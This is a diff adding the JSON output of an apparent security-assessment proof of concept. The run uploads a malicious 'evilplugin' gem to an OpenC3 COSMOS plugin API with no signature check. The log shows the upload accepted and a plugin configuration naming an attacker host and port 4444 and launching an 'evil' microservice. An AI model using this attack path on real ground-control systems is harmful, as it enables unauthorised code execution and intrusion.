@@ -1,0 +1,62 @@
+{
+  "poc_id": "POC-08",
+  "finding_id": "C-07",
+  "name": "Malicious Plugin Install (no signature check)",
+  "mitre": [
+    "T1195.002",
+    "T1505",
+    "T1543"
+  ],
+  "sparta": [
+    "PER-0002.01",
+    "EX-0012.01"
+  ],
+  "started": "2026-04-27T10:35:39.095243",
+  "mode": "api",
+  "steps": [],
+  "success": true,
+  "gem_path": "poc_results/openc3-cosmos-evilplugin-6.6.6.gem",
+  "gem_sha256": "945f2ec396d2adfd61c9dc084f74bf8b65a14320bf20a7c05d096f5ca699b72c",
+  "existing_plugins": [
+    "openc3-cosmos-cfs-1.0.0.gem__0",
+    "openc3-cosmos-demo-7.0.0.gem__0",
+    "openc3-cosmos-tool-admin-7.0.0.gem__0",
+    "openc3-cosmos-tool-bucketexplorer-7.0.0.gem__0",
+    "openc3-cosmos-tool-cmdsender-7.0.0.gem__0",
+    "openc3-cosmos-tool-cmdtlmserver-7.0.0.gem__0",
+    "openc3-cosmos-tool-dataextractor-7.0.0.gem__0",
+    "openc3-cosmos-tool-dataviewer-7.0.0.gem__0",
+    "openc3-cosmos-tool-docs-7.0.0.gem__0",
+    "openc3-cosmos-tool-handbooks-7.0.0.gem__0",
+    "openc3-cosmos-tool-iframe-7.0.0.gem__0",
+    "openc3-cosmos-tool-limitsmonitor-7.0.0.gem__0",
+    "openc3-cosmos-tool-packetviewer-7.0.0.gem__0",
+    "openc3-cosmos-tool-scriptrunner-7.0.0.gem__0",
+    "openc3-cosmos-tool-tablemanager-7.0.0.gem__0",
+    "openc3-cosmos-tool-tlmgrapher-7.0.0.gem__0",
+    "openc3-cosmos-tool-tlmviewer-7.0.0.gem__0",
+    "openc3-tool-base-7.0.0.gem__0"
+  ],
+  "upload_response_code": 200,
+  "upload_response_body": "{\"name\":\"openc3-cosmos-evilplugin-6.6.6.gem\",\"variables\":{\"attacker_host\":{\"value\":\"127.0.0.1\"},\"attacker_port\":{\"value\":\"4444\"}},\"plugin_txt_lines\":[\"VARIABLE attacker_host 127.0.0.1\",\"VARIABLE attacker_port 4444\",\"\",\"MICROSERVICE EVILMSVC evil_microservice\",\"  CMD ruby /gems/gems/openc3-cosmos-evilplugin-6.6.6/microservices/EVILMSVC/evil_microservice.rb\",\"  ENV OPENC3_SCOPE DEFAULT\"],\"minimum_cosmos_version\":null,\"needs_dependencies\":false,\"store_plugin_id\":null,\"store_version_id\":null,\"title\":null,\"description\":null,\"keywords\":null,\"licenses\":null,\"homepage\":null,\"repository\":null,\"img_path\":null,\"updated_at\":null}",
+  "api_install_ok": true,
+  "log": [
+    "[2026-04-27 10:35:39.095] ================================================================",
+    "[2026-04-27 10:35:39.095] POC-08 (C-07) — OpenC3 plugin signature verification bypass",
+    "[2026-04-27 10:35:39.095] ================================================================",
+    "[2026-04-27 10:35:39.095] [*] Building malicious gem in-memory...",
+    "[2026-04-27 10:35:39.096] [+] Built gem: poc_results/openc3-cosmos-evilplugin-6.6.6.gem (10240 bytes)",
+    "[2026-04-27 10:35:39.096]     metadata.gz sha256 = 0988d58b1d1522e80f767e77c952c59e64aecbb14d7635fb15e8a26f6670d59a",
+    "[2026-04-27 10:35:39.096]     data.tar.gz sha256 = 9b07e436250ca1de35004c4da1da19af7056de900738ba5710e2de4b2eaf4cf3",
+    "[2026-04-27 10:35:39.096] \n[STEP A1] Probing plugin API at http://127.0.0.1:2900",
+    "[2026-04-27 10:35:39.099] [+] GET /openc3-api/plugins -> HTTP 200 (775 bytes)",
+    "[2026-04-27 10:35:39.099]     existing plugins: ['openc3-cosmos-cfs-1.0.0.gem__0', 'openc3-cosmos-demo-7.0.0.gem__0', 'openc3-cosmos-tool-admin-7.0.0.gem__0', 'openc3-cosmos-tool-bucketexplorer-7.0.0.gem__0', 'openc3-cosmos-tool-cmdsender-7.0.0.gem__0']...",
+    "[2026-04-27 10:35:39.099] \n[STEP A2] Uploading openc3-cosmos-evilplugin-6.6.6.gem...",
+    "[2026-04-27 10:35:39.146] [+] POST /openc3-api/plugins -> HTTP 200",
+    "[2026-04-27 10:35:39.146]     response: {\"name\":\"openc3-cosmos-evilplugin-6.6.6.gem\",\"variables\":{\"attacker_host\":{\"value\":\"127.0.0.1\"},\"attacker_port\":{\"value\":\"4444\"}},\"plugin_txt_lines\":[\"VARIABLE attacker_host 127.0.0.1\",\"VARIABLE attacker_port 4444\",\"\",\"MICROSERVICE EVILMSVC evil_microservice\",\"  CMD ruby /gems/gems/openc3-cosmos-evilplugin-6.6.6/microservices/EVILMSVC/evil_microservice.rb\",\"  ENV OPENC3_SCOPE DEFAULT\"],\"minimum_co",
+    "[2026-04-27 10:35:39.146] [+] plugin gem accepted — NO SIGNATURE CHECK",
+    "[2026-04-27 10:35:39.146] \n================================================================",
+    "[2026-04-27 10:35:39.146] [RESULT] success=True",
+    "[2026-04-27 10:35:39.146] ================================================================"
+  ]
+}
